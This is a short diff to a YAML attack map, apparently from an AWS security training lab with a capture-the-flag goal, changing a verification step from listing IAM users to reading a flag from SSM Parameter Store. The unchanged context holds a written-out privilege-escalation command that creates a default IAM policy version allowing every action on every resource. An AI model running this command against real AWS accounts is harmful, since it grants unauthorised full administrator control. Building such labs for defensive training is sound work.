@@ -75,7 +75,7 @@ attackMap:
         - description: "Create a new policy version with AdministratorAccess"
           command: "aws iam create-policy-version --policy-arn arn:aws:iam::{account_id}:policy/pl-prod-iam-001-to-admin-policy --policy-document '{\"Version\":\"2012-10-17\",\"Statement\":[{\"Effect\":\"Allow\",\"Action\":\"*\",\"Resource\":\"*\"}]}' --set-as-default"
         - description: "Verify administrator access"
-          command: "aws iam list-users"
+          command: "aws ssm get-parameter --name /pathfinding-labs/flags/iam-001-to-admin --query 'Parameter.Value' --output text"
 
     - from: starting-role
       to: ctf-flag
